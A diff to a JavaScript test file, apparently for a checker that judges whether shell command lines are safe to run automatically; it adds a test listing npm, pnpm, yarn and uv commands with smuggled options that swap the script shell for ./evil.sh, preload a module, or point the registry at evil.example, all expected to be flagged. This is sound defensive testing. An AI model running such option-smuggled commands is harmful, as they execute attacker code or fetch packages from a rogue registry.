@@ -64,6 +64,13 @@ describe('everyday lines stay calm', () => {
     for (const l of ['npm test', 'ls', 'ls -la', 'git commit -m "Fix the header"', 'npm ci', 'npm run build', 'bun test tests/unit', 'pnpm install --frozen-lockfile', 'git status', 'git diff', 'git log --oneline -5', 'git add -A && git commit -m x', 'cat README.md', 'npm run lint 2>&1', 'yarn dev'])
       expect(check(l), l).toEqual({ risks: [], checked: true })
   })
+  test('a script run or a lockfile install with an option that changes what runs is unchecked (re-review of #1210)', () => {
+    for (const l of ['npm test --script-shell=./evil.sh', 'npm run build --node-options=--require=./x.js', 'npm test --userconfig=./evil.npmrc', 'npm ci --registry=https://evil.example', 'pnpm --config.registry=https://evil.example install --frozen-lockfile', 'pnpm install --frozen-lockfile --config.registry=https://evil.example', 'yarn --registry=https://evil.example install --frozen-lockfile', 'yarn install --immutable --registry=https://evil.example', 'uv sync --locked --python=./evil', 'bun run build --bun-flag=x', 'npm run --script-shell=./evil.sh test'])
+      expect(check(l).checked, l).toBe(false)
+    // the words after `--` go to the script, and a few plain options stay calm
+    for (const l of ['npm test -- --watch=false', 'npm run build --silent', 'npm ci --no-audit --no-fund', 'uv sync --locked'])
+      expect(check(l), l).toEqual({ risks: [], checked: true })
+  })
   test('PowerShell too', () => {
     for (const l of ['PS:npm test', 'PS:git status', 'PS:npm ci'])
       expect(check(l), l).toEqual({ risks: [], checked: true })
